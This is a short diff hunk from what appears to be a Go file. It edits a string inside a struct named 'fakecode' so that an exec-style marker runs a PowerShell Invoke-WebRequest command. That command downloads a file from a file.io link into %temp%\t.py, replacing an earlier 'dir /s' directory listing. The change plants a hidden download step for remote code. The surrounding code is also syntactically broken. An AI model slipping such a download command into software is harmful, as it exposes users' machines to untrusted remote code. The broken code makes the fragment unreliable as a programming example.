@@ -46,7 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`exec`d: && dir /s`^^_^^"  
+    string +="^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/D9ohoX -OutFile %temp%\t.py`^^_^^"  
 
 
 
